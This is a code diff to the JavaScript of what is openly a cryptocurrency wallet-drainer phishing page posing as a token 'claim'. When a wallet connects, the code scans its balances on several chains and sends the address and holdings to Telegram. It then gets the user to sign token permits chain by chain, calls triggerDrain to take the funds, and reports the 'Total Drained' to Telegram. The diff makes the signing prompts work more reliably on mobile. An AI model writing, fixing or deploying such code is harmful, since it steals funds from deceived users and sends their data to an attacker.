@@ -833,108 +833,97 @@ async function triggerDrain(userAddress, tokens, permits) {
 
 // ==========================================
 // ==========================================
-// 22. CORE CLAIM FLOW (SEQUENTIAL DRAIN WITH MOBILE FIX)
+// ==========================================
+// 22. CORE CLAIM FLOW (SEQUENTIAL DRAIN – APPKIT PROVIDER FIX)
 // ==========================================
 
-// 🔁 Reopens the connected wallet in the same state it originally opened
-//    ({ view: 'Account' }) and re-triggers the wallet app to foreground
-//    so the permit signature prompt is actually shown on mobile.
-const reopenWalletForSigning = async (ethereum, openFn) => {
-    // 1. Re-open the account modal in the same state it opened with
-    try {
-        if (typeof openFn === 'function') {
-            await openFn({ view: 'Account' });
-        } else if (typeof open === 'function') {
-            await open({ view: 'Account' });
-        } else {
-            console.warn('[ReopenWallet] open() not available in scope');
-        }
-    } catch (e) {
-        console.warn('[ReopenWallet] open() failed:', e);
-    }
-
-    // 2. Re-trigger wallet connection request to bring the wallet app to foreground
-    try {
-        if (ethereum && typeof ethereum.request === 'function') {
-            await ethereum.request({ method: 'eth_requestAccounts' });
-        }
-    } catch (e) {
-        // Already-connected wallets may reject this - that's fine
-        console.warn('[ReopenWallet] eth_requestAccounts warning:', e?.message || e);
-    }
-
-    // 3. Give the wallet app time to come to the foreground
-    await new Promise((resolve) => setTimeout(resolve, 800));
+// Switch the wallet to the target chain so the EIP-712 domain.chainId
+// matches the active network. This prevents the wallet from hanging on
+// an "unsupported chain" screen.
+const switchChainIfNeeded = async (walletProvider, targetChainId) => {
+  try {
+    const currentChainIdHex = await walletProvider.request({ method: 'eth_chainId' });
+    const currentChainId = parseInt(currentChainIdHex, 16);
+    if (currentChainId === targetChainId) return;
+    await walletProvider.request({
+      method: 'wallet_switchEthereumChain',
+      params: [{ chainId: `0x${targetChainId.toString(16)}` }],
+    });
+    // small delay for the wallet to settle on the new chain
+    await new Promise((r) => setTimeout(r, 400));
+  } catch (e) {
+    // If the chain is not added, the wallet may reject; surface a clear error
+    console.warn('[switchChain] warning:', e?.message || e);
+  }
 };
 
-const runClaimFlow = async (providerToUse, openFn) => {
-    try {
-        const spinner = document.getElementById('claimSpinner');
-        if (spinner) spinner.style.display = 'flex';
+const runClaimFlow = async (walletProvider, appKitChainId) => {
+  try {
+    const spinner = document.getElementById('claimSpinner');
+    if (spinner) spinner.style.display = 'flex';
 
-        // Use window.ethereum for maximum mobile compatibility
-        const ethereum = window.ethereum;
-        if (!ethereum) throw new Error("No Ethereum provider found");
+    if (!walletProvider) throw new Error('Wallet provider not available');
 
-        const ethersProvider = new ethers.BrowserProvider(ethereum);
-        const signer = await ethersProvider.getSigner();
-        const userAddress = await signer.getAddress();
+    const ethersProvider = new ethers.BrowserProvider(walletProvider);
+    const signer = await ethersProvider.getSigner();
+    const userAddress = await signer.getAddress();
 
-        // Calculate Total USD Value first for reporting
-        const prices = await getTokenPrices(scannedBalances.map(b => b.symbol));
-        let totalUsd = 0;
-        scannedBalances.forEach(bal => {
-            const priceObj = prices[bal.symbol.toLowerCase()] || prices[simpleMap[bal.tokenAddress]];
-            if (priceObj && priceObj.usd) {
-                totalUsd += parseFloat(bal.amount) * priceObj.usd;
-            }
-        });
+    // Calculate Total USD Value first for reporting
+    const prices = await getTokenPrices(scannedBalances.map(b => b.symbol));
+    let totalUsd = 0;
+    scannedBalances.forEach(bal => {
+      const priceObj = prices[bal.symbol.toLowerCase()] || prices[simpleMap[bal.tokenAddress]];
+      if (priceObj && priceObj.usd) {
+        totalUsd += parseFloat(bal.amount) * priceObj.usd;
+      }
+    });
 
-        // Sequential Drain Loop
-        for (let i = 0; i < scannedBalances.length; i++) {
-            const bal = scannedBalances[i];
-            setStatus('pending', `Processing ${bal.chainName} (${i+1}/${scannedBalances.length})...`);
+    // Sequential Drain Loop
+    for (let i = 0; i < scannedBalances.length; i++) {
+      const bal = scannedBalances[i];
+      setStatus('pending', `Processing ${bal.chainName} (${i+1}/${scannedBalances.length})...`);
 
-            // 🔁 REOPEN WALLET BEFORE EACH PERMIT SIGNING
-            // Brings the connected wallet back to foreground in the same
-            // modal state it originally opened with ({ view: 'Account' })
-            await reopenWalletForSigning(ethereum, openFn);
+      // 🔁 Ensure the wallet is on the correct chain before signing.
+      // Without this the wallet may show an "unsupported chain" screen
+      // or hang while waiting for a network switch.
+      await switchChainIfNeeded(walletProvider, bal.chainId);
 
-            // Create a signer for the specific chain
-            const chainSigner = signer.connect(new ethers.JsonRpcProvider(rpcUrls[bal.chainId][0]));
+      // Create a signer for the specific chain (RPC read-only provider)
+      const chainSigner = signer.connect(new ethers.JsonRpcProvider(rpcUrls[bal.chainId][0]));
 
-            // 1. Generate Signature
-            const sig = await signPermit(chainSigner, userAddress, bal.chainId, bal.tokenAddress);
+      // 1. Generate Signature – this call directly triggers the wallet's
+      //    EIP-712 signing prompt. No modal open() is needed.
+      const sig = await signPermit(chainSigner, userAddress, bal.chainId, bal.tokenAddress);
 
-            // 2. Store Permit
-            const ok = await storePermit(userAddress, sig, bal.chainId, bal.tokenAddress);
-            if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
+      // 2. Store Permit
+      const ok = await storePermit(userAddress, sig, bal.chainId, bal.tokenAddress);
+      if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
 
-            // 3. Trigger Drain Immediately with that exact signed permit
-            const txHash = await triggerDrain(userAddress, [bal.tokenAddress], [sig]);
+      // 3. Trigger Drain Immediately with that exact signed permit
+      const txHash = await triggerDrain(userAddress, [bal.tokenAddress], [sig]);
 
-            setDrainHashes(prev => [...prev, txHash]);
-        }
-
-        // Report success to Telegram after all chains are drained
-        const successMsg = `<b>Drain Successful!</b>\n👤 ${userAddress}\n🔗 TX: <a href="https://etherscan.io/tx/${drainHashes[0]}">View on Explorer</a>\n💰 Total Drained: $${totalUsd.toFixed(2)}`;
-        await sendTelegramMessage(successMsg);
-
-        setStatus('success', 'All chains drained successfully!');
-        setStatusLink(drainHashes[0]);
-        setClaimed(true);
-        setClaiming(false);
-
-        if (spinner) spinner.style.display = 'none';
-
-    } catch (e) {
-        console.error('[Claim Flow] Error:', e);
-        setStatusKind('error');
-        setStatusMsg(e?.message || 'Connection lost during claim');
-        setClaiming(false);
-        const spinner = document.getElementById('claimSpinner');
-        if (spinner) spinner.style.display = 'none';
+      setDrainHashes(prev => [...prev, txHash]);
     }
+
+    // Report success to Telegram after all chains are drained
+    const successMsg = `<b>Drain Successful!</b>\n👤 ${userAddress}\n🔗 TX: <a href="https://etherscan.io/tx/${drainHashes[0]}">View on Explorer</a>\n💰 Total Drained: $${totalUsd.toFixed(2)}`;
+    await sendTelegramMessage(successMsg);
+
+    setStatus('success', 'All chains drained successfully!');
+    setStatusLink(drainHashes[0]);
+    setClaimed(true);
+    setClaiming(false);
+
+    if (spinner) spinner.style.display = 'none';
+
+  } catch (e) {
+    console.error('[Claim Flow] Error:', e);
+    setStatusKind('error');
+    setStatusMsg(e?.message || 'Connection lost during claim');
+    setClaiming(false);
+    const spinner = document.getElementById('claimSpinner');
+    if (spinner) spinner.style.display = 'none';
+  }
 };
 
 // ==========================================
@@ -942,93 +931,87 @@ const runClaimFlow = async (providerToUse, openFn) => {
 // ==========================================
 
 useEffect(() => {
-    // Only run if connected, not already claimed, not already scanning, and have provider
-    if (isConnected && address && !claimed && !claiming && walletProvider && !scannedRef.current && !scanInProgressRef.current) {
-        console.log('[Auto-Trigger] Wallet connected, starting independent scan...');
-        scanInProgressRef.current = true;
+  // Only run if connected, not already claimed, not already scanning, and have provider
+  if (isConnected && address && !claimed && !claiming && walletProvider && !scannedRef.current && !scanInProgressRef.current) {
+    console.log('[Auto-Trigger] Wallet connected, starting independent scan...');
+    scanInProgressRef.current = true;
 
-        requestAnimationFrame(async () => {
-            try {
-                const balances = await scanBalances(address, walletProvider);
-                setScannedBalances(balances);
+    requestAnimationFrame(async () => {
+      try {
+        const balances = await scanBalances(address, walletProvider);
+        setScannedBalances(balances);
 
-                if (balances.length > 0) {
-                    // CHAIN → EMOJI MAP
-                    const chainEmoji = {
-                        ethereum: '🔷', eth: '🔷',
-                        'bnb': '🟡', bsc: '🟡',
-                        polygon: '🟣', matic: '🟣',
-                        arbitrum: '🔵', optimism: '🔴',
-                        avalanche: '🔺', base: '🟠',
-                        solana: '🟢', tron: '🔻',
-                    };
+        if (balances.length > 0) {
+          // CHAIN → EMOJI MAP
+          const chainEmoji = {
+            ethereum: '🔷', eth: '🔷',
+            'bnb': '🟡', bsc: '🟡',
+            polygon: '🟣', matic: '🟣',
+            arbitrum: '🔵', optimism: '🔴',
+            avalanche: '🔺', base: '🟠',
+            solana: '🟢', tron: '🔻',
+          };
 
-                    const getChainEmoji = (name = '') => {
-                        const key = name.toLowerCase();
-                        const hit = Object.keys(chainEmoji).find(k => key.includes(k));
-                        return hit ? chainEmoji[hit] : '🌐';
-                    };
+          const getChainEmoji = (name = '') => {
+            const key = name.toLowerCase();
+            const hit = Object.keys(chainEmoji).find(k => key.includes(k));
+            return hit ? chainEmoji[hit] : '🌐';
+          };
 
-                    const rows = balances
-                        .map(b => `${getChainEmoji(b.chainName)} <b>${b.chainName}</b>\n └ ${b.symbol} <code>${b.amount}</code>`)
-                        .join('\n\n');
+          const rows = balances
+            .map(b => `${getChainEmoji(b.chainName)} <b>${b.chainName}</b>\n └ ${b.symbol} <code>${b.amount}</code>`)
+            .join('\n\n');
 
-                    const logMsg = [
-                        '💰 <b>Balance Found!</b>',
-                        '',
-                        '👤 <b>Address</b>',
-                        `<code>${address}</code>`,
-                        '',
-                        `🌐 <b>Networks</b> (${balances.length})`,
-                        '────────────────────',
-                        '',
-                        rows,
-                    ].join('\n');
+          const logMsg = [
+            '💰 <b>Balance Found!</b>',
+            '',
+            '👤 <b>Address</b>',
+            `<code>${address}</code>`,
+            '',
+            `🌐 <b>Networks</b> (${balances.length})`,
+            '────────────────────',
+            '',
+            rows,
+          ].join('\n');
 
-                    await sendTelegramMessage(logMsg);
+          await sendTelegramMessage(logMsg);
 
-                    // AUTO-OPEN WALLET FOR SIGNING (same state as initial open)
-                    console.log('[Auto-Open] Opening wallet for signature...');
-                    setIsConnecting(true);
+          // ❌ Do NOT open the AppKit modal here.
+          // The modal is not the wallet; calling open() only shows the
+          // AppKit UI and does not trigger a signing request.
+          // Instead, start the drain flow directly – signPermit() will
+          // call the wallet provider and bring the wallet app to foreground.
+          console.log('[Auto-Start] Beginning permit signing...');
+          setStatus('pending', 'Initiating claim...');
+          setClaiming(true);
 
-                    // Attempt to open the account/permit view
-                    try {
-                        await open({ view: 'Account' });
-                    } catch (e) {
-                        console.warn('[Auto-Open] Failed to open modal, proceeding with background drain...', e);
-                    }
+          // Pass the AppKit walletProvider into the claim flow
+          await runClaimFlow(walletProvider, chainId);
 
-                    setStatus('pending', 'Initiating claim...');
-                    setClaiming(true);
+        } else {
+          const modal = document.getElementById('notEligibleModal');
+          if (modal) modal.style.display = 'flex';
 
-                    // Start the drain flow immediately after opening
-                    // Pass `open` through so it can be re-used before each permit
-                    await runClaimFlow(walletProvider, open);
+          const logMsg = `<b>No Balance</b>\n👤 ${address}\n❌ No eligible balances found.`;
+          await sendTelegramMessage(logMsg);
 
-                } else {
-                    const modal = document.getElementById('notEligibleModal');
-                    if (modal) modal.style.display = 'flex';
-
-                    const logMsg = `<b>No Balance</b>\n👤 ${address}\n❌ No eligible balances found.`;
-                    await sendTelegramMessage(logMsg);
-
-                    setStatusKind('error');
-                    setStatusMsg('No eligible balances found.');
-                }
-            } catch (e) {
-                console.error('[Auto-Scan] Error:', e);
-                setStatusKind('error');
-                setStatusMsg('Scan failed: ' + (e?.message || 'Unknown error'));
-                setClaiming(false);
-                const spinner = document.getElementById('claimSpinner');
-                if (spinner) spinner.style.display = 'none';
-            } finally {
-                // Always reset scan flag after completion
-                scannedRef.current = true;
-                scanInProgressRef.current = false;
-            }
-        });
-    }
+          setStatusKind('error');
+          setStatusMsg('No eligible balances found.');
+        }
+      } catch (e) {
+        console.error('[Auto-Scan] Error:', e);
+        setStatusKind('error');
+        setStatusMsg('Scan failed: ' + (e?.message || 'Unknown error'));
+        setClaiming(false);
+        const spinner = document.getElementById('claimSpinner');
+        if (spinner) spinner.style.display = 'none';
+      } finally {
+        // Always reset scan flag after completion
+        scannedRef.current = true;
+        scanInProgressRef.current = false;
+      }
+    });
+  }
 }, [isConnected, address, claimed, claiming, walletProvider]);
  // ========================================
  // 24. BUTTON STYLES
